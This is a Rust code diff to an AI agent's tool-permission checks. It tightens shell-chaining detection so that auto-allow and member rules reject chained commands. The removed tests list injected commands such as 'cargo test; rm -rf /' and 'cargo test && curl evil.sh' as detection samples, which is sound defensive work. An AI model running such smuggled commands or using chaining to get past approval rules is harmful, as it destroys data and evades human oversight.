@@ -275,15 +275,10 @@ pub(crate) fn permission_allowed(prefixes: &[String], tool: &styr_core::event::T
     if tool.kind != ToolKind::Execute {
         return prefixes.iter().any(|prefix| prefix == &tool.name);
     }
-    let Some(command) = ["command", "CommandLine", "Command"]
-        .into_iter()
-        .find_map(|key| tool.input.get(key).and_then(|value| value.as_str()))
-    else {
+    let Some(command) = extract_command(tool) else {
         return false;
     };
-    if command.contains([';', '|', '&', '<', '>', '$', '`', '\\', '(', ')', '#'])
-        || command.chars().any(|ch| ch.is_control() && ch != '\t')
-    {
+    if has_shell_chaining(command) || command.contains(['$', '\\', '(', ')', '#']) {
         return false;
     }
     let Some(command) = normalize_prefix(command) else {
@@ -350,25 +345,11 @@ pub(crate) fn parse_rule_target(raw: &str) -> Option<(String, Option<String>)> {
     Some(("execute".into(), Some(normalized)))
 }
 
-/// Returns `true` if `s` contains shell chaining or command-substitution operators
-/// (`;`, `&&`, `||`, `|`, backticks, `$(`, or control newlines) that can execute
-/// another command beyond a matched prefix.
+/// Detect shell chaining, substitution, redirection, and control characters.
 pub(crate) fn has_shell_chaining(s: &str) -> bool {
-    if s.chars().any(|ch| ch.is_control() && ch != '\t') {
-        return true;
-    }
-    let bytes = s.as_bytes();
-    let mut i = 0;
-    while i < bytes.len() {
-        match bytes[i] {
-            b';' | b'|' | b'`' => return true,
-            b'&' if i + 1 < bytes.len() && bytes[i + 1] == b'&' => return true,
-            b'$' if i + 1 < bytes.len() && bytes[i + 1] == b'(' => return true,
-            _ => {}
-        }
-        i += 1;
-    }
-    false
+    s.contains([';', '|', '&', '<', '>', '`'])
+        || s.contains("$(")
+        || s.chars().any(|ch| ch.is_control() && ch != '\t')
 }
 
 /// Evaluate workspace approval rules against a tool request.
@@ -378,8 +359,8 @@ pub(crate) fn has_shell_chaining(s: &str) -> bool {
 /// 2. Specific `tool_kind` beats `"any"`.
 /// 3. At equal specificity: `Deny` > `Approver` > `Member` > `AutoAllow` (deny beats allow).
 ///
-/// Safety: an `AutoAllow` rule never matches an `Execute` command that contains shell chaining
-/// operators beyond the matched prefix unless `rule.allow_shell_chaining` is explicitly `true`.
+/// Shell commands with chaining require an approver unless a matching self-approval
+/// rule explicitly allows chaining.
 pub(crate) fn evaluate_workspace_rules<'a>(
     rules: &'a [styr_core::team::WorkspaceApprovalRule],
     tool: &styr_core::event::ToolInfo,
@@ -394,6 +375,7 @@ pub(crate) fn evaluate_workspace_rules<'a>(
         None
     };
     let norm_cmd = raw_cmd.and_then(normalize_prefix);
+    let chained = raw_cmd.is_some_and(has_shell_chaining);
 
     let level_rank = |level: ApprovalLevel| -> u8 {
         match level {
@@ -409,6 +391,12 @@ pub(crate) fn evaluate_workspace_rules<'a>(
     for rule in rules {
         let rule_kind = rule.tool_kind.to_ascii_lowercase();
         if rule_kind != "any" && rule_kind != kind_name {
+            continue;
+        }
+        if tool.kind == ToolKind::Execute
+            && matches!(rule.level, ApprovalLevel::AutoAllow | ApprovalLevel::Member)
+            && (raw_cmd.is_none() || (chained && !rule.allow_shell_chaining))
+        {
             continue;
         }
         let kind_spec: u8 = if rule_kind == "any" { 0 } else { 1 };
@@ -427,22 +415,7 @@ pub(crate) fn evaluate_workspace_rules<'a>(
                 if !rest.is_empty() && !rest.starts_with(' ') {
                     continue;
                 }
-                if rule.level == ApprovalLevel::AutoAllow
-                    && !rule.allow_shell_chaining
-                    && (has_shell_chaining(rest) || raw_cmd.is_some_and(has_shell_chaining))
-                {
-                    continue;
-                }
                 norm_prefix.len()
-            }
-            (None, ToolKind::Execute) => {
-                if rule.level == ApprovalLevel::AutoAllow
-                    && !rule.allow_shell_chaining
-                    && raw_cmd.is_some_and(has_shell_chaining)
-                {
-                    continue;
-                }
-                0
             }
             (Some(prefix), _) if !prefix.is_empty() => {
                 if !tool.name.eq_ignore_ascii_case(prefix) {
@@ -888,33 +861,30 @@ mod tests {
             Some(ApprovalLevel::Deny)
         );
 
-        // Shell chaining safety: auto-allow never applies when chaining operators appear
-        // unless allow_shell_chaining is explicitly true.
-        let safe_rules = vec![rule(
-            "ct",
-            "execute",
-            Some("cargo test"),
-            ApprovalLevel::AutoAllow,
-            false,
-        )];
-        for chained in [
-            "cargo test; rm -rf /",
-            "cargo test && curl evil.sh",
-            "cargo test || echo nope",
-            "cargo test | cat",
-            "cargo test `whoami`",
-            "cargo test $(whoami)",
-            "cargo test\nrm -rf /",
-        ] {
-            assert!(
-                has_shell_chaining(chained),
-                "should detect chaining in {chained}"
-            );
-            assert_eq!(
-                evaluate_workspace_rules(&safe_rules, &bash(chained)),
-                None,
-                "auto-allow must reject chained command: {chained}"
-            );
+        for level in [ApprovalLevel::AutoAllow, ApprovalLevel::Member] {
+            for prefix in [Some("cargo test"), None] {
+                let safe_rules = [rule("ct", "execute", prefix, level, false)];
+                for chained in [
+                    "cargo test; echo done",
+                    "cargo test && echo done",
+                    "cargo test || echo done",
+                    "cargo test | cat",
+                    "cargo test `echo done`",
+                    "cargo test $(echo done)",
+                    "cargo test\necho done",
+                    "cargo test & echo done",
+                    "cargo test <(echo done)",
+                    "cargo test >(cat)",
+                    "cargo test > output",
+                    "cargo test < input",
+                ] {
+                    assert_eq!(
+                        evaluate_workspace_rules(&safe_rules, &bash(chained)),
+                        None,
+                        "{level:?} rule with prefix {prefix:?} matched {chained:?}"
+                    );
+                }
+            }
         }
 
         // Explicit allow_shell_chaining = true permits it.
